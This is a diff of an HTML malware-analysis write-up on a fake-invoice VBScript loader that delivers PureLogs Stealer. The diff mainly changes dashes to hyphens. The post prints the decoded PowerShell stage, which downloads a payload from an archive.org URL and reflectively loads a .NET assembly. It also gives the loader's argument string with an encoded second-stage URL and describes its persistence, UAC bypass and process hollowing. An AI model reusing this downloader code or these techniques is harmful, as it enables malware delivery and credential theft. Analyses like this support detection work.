@@ -1,11 +1,11 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-<meta charset="UTF–8">
-<meta name="viewport" content="width=device–width, initial–scale=1.0">
-<title>Fake PDF Leading to PureLogs Stealer – A Multi–Stage VBScript Loader Analysis | Tracepoint</title>
-<!–– No–flash theme boot – must be first ––>
-<script src="/Tracepoint/js/theme–boot.js?v=4"></script>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Fake PDF Leading to PureLogs Stealer - A Multi-Stage VBScript Loader Analysis | Tracepoint</title>
+<!-- No-flash theme boot - must be first -->
+<script src="/Tracepoint/js/theme-boot.js?v=4"></script>
 <link rel="stylesheet" href="/Tracepoint/css/styles.css?v=4">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
@@ -13,20 +13,20 @@
 <style>
 /* Additional styles for this specific page */
 .container {
-  max–width: 980px;
+  max-width: 980px;
   margin: 20px auto 60px;
   padding: 0 16px;
 }
 .content {
-  background: var(––card–bg);
-  border–radius: 12px;
+  background: var(--card-bg);
+  border-radius: 12px;
   padding: 28px;
-  box–shadow: 0 8px 28px rgba(0, 0, 0, 0.35);
+  box-shadow: 0 8px 28px rgba(0, 0, 0, 0.35);
 }
 h2, h3, h4 {
-  text–align: center;
-  margin–top: 60px;
-  margin–bottom: 20px;
+  text-align: center;
+  margin-top: 60px;
+  margin-bottom: 20px;
   position: relative;
 }
 h2::after, h3::after, h4::after {
@@ -34,234 +34,234 @@ h2::after, h3::after, h4::after {
   display: block;
   width: 60px;
   height: 2px;
-  background: var(––accent–purple);
+  background: var(--accent-purple);
   margin: 10px auto 0;
 }
-h2 { font–size: 1.8em; }
-h3 { font–size: 1.4em; }
-h4 { font–size: 1.2em; }
+h2 { font-size: 1.8em; }
+h3 { font-size: 1.4em; }
+h4 { font-size: 1.2em; }
 p {
-  line–height: 1.65;
+  line-height: 1.65;
   margin: 12px 0;
 }
 ul, ol {
-  margin–left: 20px;
-  line–height: 1.65;
+  margin-left: 20px;
+  line-height: 1.65;
 }
 a {
-  color: var(––accent–purple);
-  text–decoration: none;
-  border–bottom: 1px dotted var(––accent–purple);
+  color: var(--accent-purple);
+  text-decoration: none;
+  border-bottom: 1px dotted var(--accent-purple);
 }
 a:hover {
   color: #000;
-  border–bottom–color: #000;
+  border-bottom-color: #000;
 }
 pre {
   background: #000;
-  color: var(––text–primary);
+  color: var(--text-primary);
   padding: 14px 16px;
-  border–radius: 8px;
+  border-radius: 8px;
   overflow: auto;
-  border: 1px solid var(––accent–purple–border);
+  border: 1px solid var(--accent-purple-border);
   margin: 14px 0;
-  font–family: "Courier New", ui–monospace, SFMono–Regular, Menlo, Consolas, "Liberation Mono", monospace;
-  font–size: 0.9em;
+  font-family: "Courier New", ui-monospace, SFMono-Regular, Menlo, Consolas, "Liberation Mono", monospace;
+  font-size: 0.9em;
 }
 .callout {
-  border: 1px dashed var(––accent–purple–border);
-  background: var(––accent–purple–light);
+  border: 1px dashed var(--accent-purple-border);
+  background: var(--accent-purple-light);
   padding: 14px;
-  border–radius: 8px;
+  border-radius: 8px;
   margin: 18px 0;
 }
-code.inline–code {
+code.inline-code {
   background: rgba(138, 43, 226, 0.15);
   color: #e0e0e0;
   padding: 2px 6px;
-  border–radius: 3px;
+  border-radius: 3px;
   border: 1px solid rgba(138, 43, 226, 0.4);
-  font–family: "Courier New", ui–monospace, SFMono–Regular, Menlo, Consolas, "Liberation Mono", monospace;
-  font–size: 0.9em;
-  font–weight: 500;
-  text–shadow: 0 0 4px rgba(138, 43, 226, 0.3);
-  box–shadow: 0 0 8px rgba(138, 43, 226, 0.1);
+  font-family: "Courier New", ui-monospace, SFMono-Regular, Menlo, Consolas, "Liberation Mono", monospace;
+  font-size: 0.9em;
+  font-weight: 500;
+  text-shadow: 0 0 4px rgba(138, 43, 226, 0.3);
+  box-shadow: 0 0 8px rgba(138, 43, 226, 0.1);
   transition: all 0.2s ease;
 }
 
-code.inline–code:hover {
+code.inline-code:hover {
   background: rgba(138, 43, 226, 0.25);
-  border–color: rgba(138, 43, 226, 0.6);
-  text–shadow: 0 0 6px rgba(138, 43, 226, 0.5);
-  box–shadow: 0 0 12px rgba(138, 43, 226, 0.2);
+  border-color: rgba(138, 43, 226, 0.6);
+  text-shadow: 0 0 6px rgba(138, 43, 226, 0.5);
+  box-shadow: 0 0 12px rgba(138, 43, 226, 0.2);
 }
 
-.callout code.inline–code {
+.callout code.inline-code {
   background: none;
-  color: var(––text–secondary);
+  color: var(--text-secondary);
   border: none;
   padding: 0;
 }
 
 .figure {
   margin: 18px 0;
-  text–align: center;
+  text-align: center;
 }
 .figure img {
-  max–width: 100%;
+  max-width: 100%;
   height: auto;
-  border–radius: 8px;
+  border-radius: 8px;
   border: 1px solid rgba(0,0,0,0.15);
-  box–shadow: 0 6px 18px rgba(0,0,0,0.25);
-  cursor: zoom–in;
+  box-shadow: 0 6px 18px rgba(0,0,0,0.25);
+  cursor: zoom-in;
 }
 .figure figcaption {
   color: #222;
-  font–size: 13px;
-  margin–top: 6px;
+  font-size: 13px;
+  margin-top: 6px;
 }
 table {
   width: 100%;
-  border–collapse: collapse;
+  border-collapse: collapse;
   margin: 12px 0;
 }
 th, td {
   border: 1px solid #e2e2f0;
   padding: 8px 10px;
-  vertical–align: top;
+  vertical-align: top;
 }
 th {
   background: #f6f5fe;
-  text–align: left;
+  text-align: left;
 }
-.meta–top {
+.meta-top {
   color: #2a2a2a;
-  font–size: 14px;
-  margin–bottom: 8px;
+  font-size: 14px;
+  margin-bottom: 8px;
 }
 .badge {
-  display: inline–block;
-  font–size: 12px;
+  display: inline-block;
+  font-size: 12px;
   padding: 2px 8px;
-  border–radius: 999px;
+  border-radius: 999px;
   color: #fff;
-  background: linear–gradient(135deg, #6a11cb, #2575fc);
-  margin–left: 6px;
+  background: linear-gradient(135deg, #6a11cb, #2575fc);
+  margin-left: 6px;
 }
 .back {
-  margin–bottom: 14px;
+  margin-bottom: 14px;
 }
 .back a {
   color: #fff;
-  border–bottom: 1px dotted #fff;
-  text–decoration: none;
+  border-bottom: 1px dotted #fff;
+  text-decoration: none;
 }
-.table–container { overflow–x: auto; }
+.table-container { overflow-x: auto; }
 .lightbox {
   position: fixed; inset: 0;
   background: rgba(15,15,23,.95);
-  display: grid; place–items: center;
+  display: grid; place-items: center;
   opacity: 0; visibility: hidden;
   transition: .2s ease;
-  z–index: 9999;
+  z-index: 9999;
 }
 .lightbox.show { opacity: 1; visibility: visible; }
 .lightbox img {
-  max–width: 92vw; max–height: 90vh;
-  object–fit: contain; border–radius: 10px;
-  box–shadow: 0 10px 30px rgba(0,0,0,.6);
+  max-width: 92vw; max-height: 90vh;
+  object-fit: contain; border-radius: 10px;
+  box-shadow: 0 10px 30px rgba(0,0,0,.6);
   background: #000;
 }
 .lightbox .caption {
-  color: #fff; margin–top: 10px; text–align: center; max–width: 92vw;
-  font–size: 14px; opacity: .9;
+  color: #fff; margin-top: 10px; text-align: center; max-width: 92vw;
+  font-size: 14px; opacity: .9;
 }
 .lightbox .btn {
-  position: absolute; top: 50%; transform: translateY(–50%);
-  background: rgba(0,0,0,.5); color: #fff; border: 1px solid var(––accent–purple–border);
-  width: 42px; height: 42px; border–radius: 999px; font–size: 22px;
-  display: grid; place–items: center; cursor: pointer; user–select: none;
+  position: absolute; top: 50%; transform: translateY(-50%);
+  background: rgba(0,0,0,.5); color: #fff; border: 1px solid var(--accent-purple-border);
+  width: 42px; height: 42px; border-radius: 999px; font-size: 22px;
+  display: grid; place-items: center; cursor: pointer; user-select: none;
 }
 .lightbox .btn:hover { background: rgba(0,0,0,.75); }
 .lightbox .prev { left: 16px; }
 .lightbox .next { right: 16px; }
 .lightbox .close {
-  top: 16px; right: 16px; transform: none; width: 38px; height: 38px; font–size: 20px;
+  top: 16px; right: 16px; transform: none; width: 38px; height: 38px; font-size: 20px;
 }
-.content–layout {
+.content-layout {
   display: block;
   position: relative;
-  padding–left: 220px;
+  padding-left: 220px;
 }
-.side–nav {
+.side-nav {
   position: fixed;
   left: 32px;
   top: 50%;
-  transform: translateY(–50%);
+  transform: translateY(-50%);
   width: 180px;
-  max–height: calc(100vh – 140px);
+  max-height: calc(100vh - 140px);
   overflow: auto;
   background: rgba(12, 10, 26, 0.94);
-  backdrop–filter: blur(8px);
-  border: 1px solid var(––accent–purple–border);
-  border–radius: 12px;
+  backdrop-filter: blur(8px);
+  border: 1px solid var(--accent-purple-border);
+  border-radius: 12px;
   padding: 12px 12px;
-  box–shadow: 0 12px 28px rgba(0,0,0,0.45);
-  z–index: 2000;
+  box-shadow: 0 12px 28px rgba(0,0,0,0.45);
+  z-index: 2000;
 }
-.side–nav h4 {
+.side-nav h4 {
   margin: 0 0 10px;
-  font–size: 14px;
-  text–align: left;
-  color: var(––text–primary);
-  white–space: nowrap;
+  font-size: 14px;
+  text-align: left;
+  color: var(--text-primary);
+  white-space: nowrap;
 }
-.side–nav ul {
-  list–style: none;
+.side-nav ul {
+  list-style: none;
   padding: 0;
   margin: 0;
   display: grid;
   gap: 8px;
 }
-.side–nav a {
+.side-nav a {
   border: 1px solid transparent;
-  border–radius: 8px;
+  border-radius: 8px;
   padding: 8px 10px;
   display: block;
-  color: var(––text–primary);
+  color: var(--text-primary);
   background: rgba(138, 43, 226, 0.08);
   transition: all 0.15s ease;
-  white–space: nowrap;
+  white-space: nowrap;
 }
 .content {
-  color: var(––text–primary) !important;
+  color: var(--text-primary) !important;
 }
 .content strong, .content em, .content span {
-  color: var(––text–primary) !important;
+  color: var(--text-primary) !important;
 }
 .content table {
-  color: var(––text–primary) !important;
+  color: var(--text-primary) !important;
 }
-.side–nav a:hover {
-  border–color: var(––accent–purple–border);
+.side-nav a:hover {
+  border-color: var(--accent-purple-border);
   background: rgba(138, 43, 226, 0.16);
   color: #fff;
 }
 .content, .content p, .content li, .content ul, .content ol, .content td, .content th {
-  color: var(––text–secondary);
+  color: var(--text-secondary);
 }
-@media (max–width: 1200px) {
-  .side–nav {
+@media (max-width: 1200px) {
+  .side-nav {
     position: relative;
     top: 0;
     left: 0;
     width: 100%;
-    max–height: none;
-    margin–bottom: 16px;
+    max-height: none;
+    margin-bottom: 16px;
     transform: none;
   }
-  .content–layout {
-    padding–left: 0;
+  .content-layout {
+    padding-left: 0;
   }
 }
 </style>
@@ -279,25 +279,25 @@ th {
 </nav>
 </header>
 
-<!–– Theme Toggle ––>
-<button id="theme–toggle" class="theme–toggle" aria–label="Toggle theme">🌙</button>
+<!-- Theme Toggle -->
+<button id="theme-toggle" class="theme-toggle" aria-label="Toggle theme">🌙</button>
 <div class="container">
 <div class="back"><a href="/Tracepoint/blog/writeups/">← Back to Writeups</a></div>
-<div class="content–layout">
-<aside class="side–nav" aria–label="Section navigation">
+<div class="content-layout">
+<aside class="side-nav" aria-label="Section navigation">
   <h4>On this page</h4>
   <ul>
-    <li><a href="#executive–summary">Executive Summary</a></li>
+    <li><a href="#executive-summary">Executive Summary</a></li>
     <li><a href="#analysis">Analysis</a></li>
-    <li><a href="#payload–extraction–and–analysis">Payload extraction</a></li>
-    <li><a href="#payload–execution–dynamicmemory–analysis–some–osint">Execution &amp; OSINT</a></li>
-    <li><a href="#key–takeaways">Key Takeaways</a></li>
+    <li><a href="#payload-extraction-and-analysis">Payload extraction</a></li>
+    <li><a href="#payload-execution-dynamicmemory-analysis-some-osint">Execution &amp; OSINT</a></li>
+    <li><a href="#key-takeaways">Key Takeaways</a></li>
     <li><a href="#iocs">IOCs</a></li>
   </ul>
 </aside>
 <div class="content">
-<div class="meta–top">
-<strong>Fake PDF Leading to PureLogs Stealer – A Multi–Stage VBScript Loader Analysis</strong>
+<div class="meta-top">
+<strong>Fake PDF Leading to PureLogs Stealer - A Multi-Stage VBScript Loader Analysis</strong>
 <span class="badge">DFIR</span>
 <span class="badge">Malware Analysis</span>
 <span class="badge">Threat Research</span>
@@ -305,11 +305,11 @@ th {
 <hr>
 <hr />
 
-<h2 id="executive–summary"><strong>Executive Summary</strong></h2>
-<p>This analysis examines a malicious VBScript sample named <code class="inline–code">FACTURA_PDF.vbs</code>, first observed in the wild on December 18, 2025. The sample is reportedly distributed via malspam campaigns and appears to primarily target Spanish–speaking users by masquerading as a legitimate invoice PDF.</p>
-<p>Rather than acting as a simple dropper, the script functions as a heavily obfuscated, multi–stage loader. It employs excessive padding, Unicode–based obfuscation, steganographic payload storage, and reflective .NET loading to evade static detection and minimize on–disk artifacts. Execution is staged through VBScript and PowerShell, with each layer deferring meaningful behavior until runtime.</p>
-<p>The infection chain culminates in the in–memory execution of a .NET loader that retrieves an external payload and injects it into a legitimate Windows binary (<code class="inline–code">RegAsm.exe</code>) using process hollowing. Analysis of the final payload, combined with observed runtime behavior and code–level traits, strongly associates the activity with PureLogs Stealer, a credential–harvesting malware family commonly distributed via phishing campaigns.</p>
-<p>This case highlights a broader trend in modern malware delivery: modular loader chains, abuse of trusted system binaries, and fileless execution designed to evade traditional endpoint detection and complicate forensic analysis. Detecting and investigating threats of this nature requires behavioral telemetry and memory–based analysis rather than reliance on disk artifacts alone.</p>
+<h2 id="executive-summary"><strong>Executive Summary</strong></h2>
+<p>This analysis examines a malicious VBScript sample named <code class="inline-code">FACTURA_PDF.vbs</code>, first observed in the wild on December 18, 2025. The sample is reportedly distributed via malspam campaigns and appears to primarily target Spanish-speaking users by masquerading as a legitimate invoice PDF.</p>
+<p>Rather than acting as a simple dropper, the script functions as a heavily obfuscated, multi-stage loader. It employs excessive padding, Unicode-based obfuscation, steganographic payload storage, and reflective .NET loading to evade static detection and minimize on-disk artifacts. Execution is staged through VBScript and PowerShell, with each layer deferring meaningful behavior until runtime.</p>
+<p>The infection chain culminates in the in-memory execution of a .NET loader that retrieves an external payload and injects it into a legitimate Windows binary (<code class="inline-code">RegAsm.exe</code>) using process hollowing. Analysis of the final payload, combined with observed runtime behavior and code-level traits, strongly associates the activity with PureLogs Stealer, a credential-harvesting malware family commonly distributed via phishing campaigns.</p>
+<p>This case highlights a broader trend in modern malware delivery: modular loader chains, abuse of trusted system binaries, and fileless execution designed to evade traditional endpoint detection and complicate forensic analysis. Detecting and investigating threats of this nature requires behavioral telemetry and memory-based analysis rather than reliance on disk artifacts alone.</p>
 
 <h2 id="analysis"><strong>Analysis</strong></h2>
 <p>As the original delivery vector for this script is unknown, the analysis begins directly with the script itself.</p>
@@ -324,55 +324,55 @@ postnasal = postnasal &amp; "ʋⅱ॰▾Ὁ⏆⒄🕩ศ௱ݢਟ۹⣨᧾"</code>
 </figure>
 <p>These statements do not contribute to program logic or execution. Instead, they exist purely as <strong>padding and noise</strong>, dramatically inflating the script size and obscuring its true behavior. This technique is commonly used to overwhelm analysts, evade heuristic scanning, and degrade the effectiveness of static inspection tools.</p>
 
-<h3 id="first–variable–pinakiolite">First variable – <code class="inline–code">pinakiolite</code></h3>
+<h3 id="first-variable-pinakiolite">First variable - <code class="inline-code">pinakiolite</code></h3>
 <figure class="figure">
   <img src="./assets/pinakiolite.png" alt="pinakiolite">
   <figcaption>pinakiolite</figcaption>
 </figure>
-<p>The script defines a variable named <code class="inline–code">pinakiolite</code>, which at first glance appears to be an unintelligible, Unicode–heavy string. Despite its visual complexity, this variable does not implement encryption or a custom encoding scheme. Instead, it acts as a <strong>container for a Base64–encoded payload</strong>, intentionally polluted with recurring Unicode padding characters.</p>
-<p>These padding characters are inserted in a consistent pattern between legitimate Base64 characters. Their purpose is to disrupt simple string extraction, break naïve Base64 decoders, and evade signature–based detection, while remaining trivial to remove programmatically later in execution.</p>
+<p>The script defines a variable named <code class="inline-code">pinakiolite</code>, which at first glance appears to be an unintelligible, Unicode-heavy string. Despite its visual complexity, this variable does not implement encryption or a custom encoding scheme. Instead, it acts as a <strong>container for a Base64-encoded payload</strong>, intentionally polluted with recurring Unicode padding characters.</p>
+<p>These padding characters are inserted in a consistent pattern between legitimate Base64 characters. Their purpose is to disrupt simple string extraction, break naïve Base64 decoders, and evade signature-based detection, while remaining trivial to remove programmatically later in execution.</p>
 
-<h3 id="constructing–the–execution–command–miriam">Constructing the execution command – <code class="inline–code">Miriam</code></h3>
+<h3 id="constructing-the-execution-command-miriam">Constructing the execution command - <code class="inline-code">Miriam</code></h3>
 <figure class="figure">
   <img src="./assets/Dim Miriam.png" alt="Dim Miriam">
   <figcaption>Dim Miriam</figcaption>
 </figure>
-<p>Later in the script, a variable named <code class="inline–code">Miriam</code> is defined. This variable assembles a full PowerShell command line by joining multiple string fragments together. Like <code class="inline–code">pinakiolite</code>, these fragments are interspersed with the same Unicode padding patterns.</p>
-<p>Once cleaned, the reconstructed command performs Base64 decoding of the payload stored in <code class="inline–code">pinakiolite</code> and pipes the resulting PowerShell code directly into <code class="inline–code">Invoke–Expression</code>, enabling in–memory execution without writing a decoded script to disk.</p>
+<p>Later in the script, a variable named <code class="inline-code">Miriam</code> is defined. This variable assembles a full PowerShell command line by joining multiple string fragments together. Like <code class="inline-code">pinakiolite</code>, these fragments are interspersed with the same Unicode padding patterns.</p>
+<p>Once cleaned, the reconstructed command performs Base64 decoding of the payload stored in <code class="inline-code">pinakiolite</code> and pipes the resulting PowerShell code directly into <code class="inline-code">Invoke-Expression</code>, enabling in-memory execution without writing a decoded script to disk.</p>
 
-<h3 id="preparing–hidden–execution–with–wmi">Preparing hidden execution with WMI</h3>
+<h3 id="preparing-hidden-execution-with-wmi">Preparing hidden execution with WMI</h3>
 <figure class="figure">
   <img src="./assets/WMI.png" alt="WMI">
   <figcaption>WMI</figcaption>
 </figure>
-<p>This section prepares a silent execution context using Windows Management Instrumentation (WMI). The script connects to the <code class="inline–code">root\cimv2</code> namespace and retrieves the <code class="inline–code">Win32_ProcessStartup</code> class, from which it creates a startup configuration object.</p>
-<p>By explicitly setting <code class="inline–code">ShowWindow = 0</code>, the script ensures that any process launched using this configuration will execute without displaying a visible window. At this stage, no process is created; this step solely defines how the process should behave once it is launched, ensuring stealthy execution.</p>
+<p>This section prepares a silent execution context using Windows Management Instrumentation (WMI). The script connects to the <code class="inline-code">root\cimv2</code> namespace and retrieves the <code class="inline-code">Win32_ProcessStartup</code> class, from which it creates a startup configuration object.</p>
+<p>By explicitly setting <code class="inline-code">ShowWindow = 0</code>, the script ensures that any process launched using this configuration will execute without displaying a visible window. At this stage, no process is created; this step solely defines how the process should behave once it is launched, ensuring stealthy execution.</p>
 
-<h3 id="creating–the–process">Creating the process</h3>
+<h3 id="creating-the-process">Creating the process</h3>
 <figure class="figure">
   <img src="./assets/processcreate.png" alt="processcreate">
   <figcaption>processcreate</figcaption>
 </figure>
-<p>This is the point where execution actually occurs. The script invokes WMI’s <code class="inline–code">Win32_Process.Create</code> method, passing the previously constructed <code class="inline–code">Miriam</code> string as the command line. Before execution, <code class="inline–code">Miriam</code> is sanitized by removing the two Unicode padding patterns, revealing the true PowerShell command.</p>
-<p>The process is created using the earlier <code class="inline–code">reproving</code> startup object, enforcing hidden execution (<code class="inline–code">ShowWindow = 0</code>). The variables <code class="inline–code">Batswana</code> and <code class="inline–code">woodstone</code> are used to capture the return status and process ID from the WMI call, completing a fully silent process creation and execution chain.</p>
+<p>This is the point where execution actually occurs. The script invokes WMI’s <code class="inline-code">Win32_Process.Create</code> method, passing the previously constructed <code class="inline-code">Miriam</code> string as the command line. Before execution, <code class="inline-code">Miriam</code> is sanitized by removing the two Unicode padding patterns, revealing the true PowerShell command.</p>
+<p>The process is created using the earlier <code class="inline-code">reproving</code> startup object, enforcing hidden execution (<code class="inline-code">ShowWindow = 0</code>). The variables <code class="inline-code">Batswana</code> and <code class="inline-code">woodstone</code> are used to capture the return status and process ID from the WMI call, completing a fully silent process creation and execution chain.</p>
 
-<h3 id="decoding–the–script">Decoding the script:</h3>
+<h3 id="decoding-the-script">Decoding the script:</h3>
 <p>With the help of a little python magic, I was able to extract the base64 blob out of the script</p>
 <figure class="figure">
   <img src="./assets/cyberchef.png" alt="cyberchef">
   <figcaption>cyberchef</figcaption>
 </figure>
 <p>Decoded script:</p>
-<pre><code>$pilpulistic = New–Object System.Net.WebClient;
-$pilpulistic.Headers.Add("User–Agent", "Mozilla/5.0");
+<pre><code>$pilpulistic = New-Object System.Net.WebClient;
+$pilpulistic.Headers.Add("User-Agent", "Mozilla/5.0");
 $pilpulistic.Headers.Add("Accept", "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8");
-$pilpulistic.Headers.Add("Accept–Language", "en–US,en;q=0.9");
+$pilpulistic.Headers.Add("Accept-Language", "en-US,en;q=0.9");
 
 $locustid = 'https://ia801709.us.archive.org/8/items/optimized_msi_20251216_1724/optimized_MSI.png';
 $Veluws = $pilpulistic.DownloadData($locustid);
 $graphitic = [System.Text.Encoding]::ASCII.GetString($Veluws);
 
-if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
+if ($graphitic -match 'BaseStart-(.*?)-BaseEnd') {
     $newcomers = $matches[1];
     $backrowers = [Reflection.Assembly]::Load(
         [Convert]::FromBase64String($newcomers)
@@ -382,16 +382,16 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
     $argsString = [System.Text.Encoding]::UTF8.GetString(
         [System.Convert]::FromBase64String($argsBase64)
     );
-    $args = $argsString –split ',' | ForEach–Object { $_.Trim('''"' ) };
+    $args = $argsString -split ',' | ForEach-Object { $_.Trim('''"' ) };
 
     [ClassLibrary1.Class1].GetMethod("VAI").Invoke($null, $args);
 }
 
 </code></pre>
-<p>Even without fully decoding every downstream component, several high–confidence behaviors and artifacts are immediately apparent.</p>
-<p>First, the script downloads a file masquerading as a PNG image from an Archive.org–hosted URL:</p>
+<p>Even without fully decoding every downstream component, several high-confidence behaviors and artifacts are immediately apparent.</p>
+<p>First, the script downloads a file masquerading as a PNG image from an Archive.org-hosted URL:</p>
 <pre><code>https[:]//ia801709.us[.]archive[.]org/8/items/optimized_msi_20251216_1724/optimized_MSI[.]png</code></pre>
-<p>Despite its file extension and hosting location, the downloaded content is not processed as an image. Instead, it is converted directly into an ASCII string and searched for explicit <code class="inline–code">BaseStart</code> and <code class="inline–code">BaseEnd</code> markers. These markers delimit an embedded Base64 payload, which is extracted and loaded directly into memory as a .NET assembly using <code class="inline–code">Reflection.Assembly::Load</code>. At no point is this assembly written to disk.</p>
+<p>Despite its file extension and hosting location, the downloaded content is not processed as an image. Instead, it is converted directly into an ASCII string and searched for explicit <code class="inline-code">BaseStart</code> and <code class="inline-code">BaseEnd</code> markers. These markers delimit an embedded Base64 payload, which is extracted and loaded directly into memory as a .NET assembly using <code class="inline-code">Reflection.Assembly::Load</code>. At no point is this assembly written to disk.</p>
 <figure class="figure">
   <img src="./assets/msi.png" alt="msi">
   <figcaption>msi</figcaption>
@@ -402,15 +402,15 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 </figure>
 <p>The script then decodes a second Base64 blob, which resolves not to executable code but to a structured argument string:</p>
 <pre><code>'=QHe05yculWYoNGIwQzLtFmcn9iNwEjL1UTMuUDNy4iM3EzLvoDc0RHa','','C:\Users\Public\Downloads\','Ru00YdsAsu','RegAsm','','RegAsm','','URL','C:\Users\Public\Downloads\','Ru00YdsAsu','vbs','1','','Ofcn6pZaAo','0','','',''</code></pre>
-<p>One of the values within this argument set is itself Base64–encoded and reversed. When decoded, it reveals an external network resource:</p>
+<p>One of the values within this argument set is itself Base64-encoded and reversed. When decoded, it reveals an external network resource:</p>
 <pre><code>http[:]//172.245[.]155[.]106/gram/40chains[.]txt</code></pre>
-<p>This indicates that the in–memory .NET assembly is parameter–driven and designed to retrieve additional content at runtime. The decoded argument list, including the external URL, is passed into the <code class="inline–code">VAI</code> method of <code class="inline–code">ClassLibrary1.Class1</code>, which is responsible for loading and processing the contents of the referenced text file entirely in memory.</p>
+<p>This indicates that the in-memory .NET assembly is parameter-driven and designed to retrieve additional content at runtime. The decoded argument list, including the external URL, is passed into the <code class="inline-code">VAI</code> method of <code class="inline-code">ClassLibrary1.Class1</code>, which is responsible for loading and processing the contents of the referenced text file entirely in memory.</p>
 <p>The txt file is another base64 encoded payload (PE), but this time it's reversed.</p>
 <figure class="figure">
   <img src="./assets/40 chains.png" alt="40 chains">
   <figcaption>40 chains</figcaption>
 </figure>
-<p>At this stage, the execution chain clearly extends beyond the initial loader stages: VBScript serves as the heavily obfuscated entry point, PowerShell acts as a transient loader, a PNG file is abused as a payload container, and a .NET assembly orchestrates further execution using externally hosted content. Each layer deliberately minimizes on–disk artifacts and defers meaningful behavior until later stages, complicating static analysis and early detection.</p>
+<p>At this stage, the execution chain clearly extends beyond the initial loader stages: VBScript serves as the heavily obfuscated entry point, PowerShell acts as a transient loader, a PNG file is abused as a payload container, and a .NET assembly orchestrates further execution using externally hosted content. Each layer deliberately minimizes on-disk artifacts and defers meaningful behavior until later stages, complicating static analysis and early detection.</p>
 <figure class="figure">
   <img src="./assets/cyberchef2.png" alt="cyberchef2">
   <figcaption>cyberchef2</figcaption>
@@ -421,11 +421,11 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 </figure>
 
 <hr />
-<h2 id="payload–extraction–and–analysis"><strong>Payload extraction and analysis</strong></h2>
+<h2 id="payload-extraction-and-analysis"><strong>Payload extraction and analysis</strong></h2>
 <p><strong>optimized_MSI.png:</strong></p>
-<p>The url hosting this sample is dead at the time of writing this write up but can be recovered via <code class="inline–code">malshare</code>.</p>
+<p>The url hosting this sample is dead at the time of writing this write up but can be recovered via <code class="inline-code">malshare</code>.</p>
 <p>for the same of simplicity, I named the extracted payload png.dll.</p>
-<p>What we are mainly after in this sample is the <code class="inline–code">VAI</code> method from <code class="inline–code">ClassLibrary1.Class1</code> as it's the core malicious logic of the reflective .NET loader extracted from the PNG file.</p>
+<p>What we are mainly after in this sample is the <code class="inline-code">VAI</code> method from <code class="inline-code">ClassLibrary1.Class1</code> as it's the core malicious logic of the reflective .NET loader extracted from the PNG file.</p>
 <figure class="figure">
   <img src="./assets/png 1.png" alt="png 1">
   <figcaption>png 1</figcaption>
@@ -438,13 +438,13 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
   <img src="./assets/png3.png" alt="png3">
   <figcaption>png3</figcaption>
 </figure>
-<p>The VAI method in ClassLibrary1.Class1, extracted from the PNG–embedded .NET assembly, is the malware's primary entry point. This static void method takes 19 string parameters from the PowerShell loader, controlling persistence, evasion, escalation, and payload injection. Decompilation via dnSpy exposes heavy obfuscation: dead comparisons (e.g., –75 &lt; 91), XOR control flow, infinite loops, and encrypted strings via Unicode–escaped helpers.</p>
+<p>The VAI method in ClassLibrary1.Class1, extracted from the PNG-embedded .NET assembly, is the malware's primary entry point. This static void method takes 19 string parameters from the PowerShell loader, controlling persistence, evasion, escalation, and payload injection. Decompilation via dnSpy exposes heavy obfuscation: dead comparisons (e.g., -75 &lt; 91), XOR control flow, infinite loops, and encrypted strings via Unicode-escaped helpers.</p>
 <p>Method signature:</p>
 <pre><code>public static void VAI(string encodedUrlPayload, string flagRegStartup, string vbsPath, string vbsName, string clrPath, string nativeDllPath, string nativeDllName, string flagTaskPersistence, string payloadUrl, string outputPath, string outputName, string fileExt, string intervalMinutes, string flagStartupTask, string schedulerTaskName, string vmDetectionName, string flagUacStart, string uacPayloadUrl, string uacCommand)</code></pre>
 <p>Deobfuscated flow:</p>
 <ol>
-  <li><strong>Task Persistence</strong>: If flagTaskPersistence == "1": Calls Class15.VerificarMinutos(...) to set interval–based scheduled tasks for re–downloading/executing from payloadUrl using Microsoft.Win32.TaskScheduler.</li>
-  <li><strong>Startup Task</strong>: If flagStartupTask == "1": Calls \uE077.\uE000(...) for login–triggered tasks.</li>
+  <li><strong>Task Persistence</strong>: If flagTaskPersistence == "1": Calls Class15.VerificarMinutos(...) to set interval-based scheduled tasks for re-downloading/executing from payloadUrl using Microsoft.Win32.TaskScheduler.</li>
+  <li><strong>Startup Task</strong>: If flagStartupTask == "1": Calls \uE077.\uE000(...) for login-triggered tasks.</li>
   <li><strong>Registry Persistence</strong>: If flagRegStartup == "1": Calls \uE076.\uE000(...) to add HKCU\Run key with VBS wrapper.</li>
   <li><strong>VM Detection</strong>: If vmDetectionName == "1": Calls \uE079.\uE000() for sandbox checks.</li>
   <li><strong>UAC Bypass</strong>: If flagUacStart == "1" and not elevated: Calls \uE065.\uE002() for escalation.</li>
@@ -476,32 +476,32 @@ if ($graphitic –match 'BaseStart–(.*?)–BaseEnd') {
 </figure>
 
 <div class="callout">
-  <p><strong>[Note]</strong><br>A key insight from decompiling the VAI method is that persistence mechanisms are not always active–they are conditionally triggered by specific flags in the 19–parameter argument array passed from the PowerShell loader. These flags (e.g., flagRegStartup, flagTaskPersistence, flagStartupTask) must resolve to "1" (via \uE36D.\uE2F1(flag..., \uE0BF.\uE000(211901))) to enable behaviors such as registry modifications or scheduled task creation. In the original script's decoded Base64 blob, the arguments are:</p>
+  <p><strong>[Note]</strong><br>A key insight from decompiling the VAI method is that persistence mechanisms are not always active—they are conditionally triggered by specific flags in the 19-parameter argument array passed from the PowerShell loader. These flags (e.g., flagRegStartup, flagTaskPersistence, flagStartupTask) must resolve to "1" (via \uE36D.\uE2F1(flag..., \uE0BF.\uE000(211901))) to enable behaviors such as registry modifications or scheduled task creation. In the original script's decoded Base64 blob, the arguments are:</p>
   <pre><code>'=QHe05yculWYoNGIwQzLtFmcn9iNwEjL1UTMuUDNy4iM3EzLvoDc0RHa','','C:\Users\Public\Downloads\','Ru00YdsAsu','RegAsm','','RegAsm','','URL','C:\Users\Public\Downloads\','Ru00YdsAsu','vbs','1','','Ofcn6pZaAo','0','','',''</code></pre>
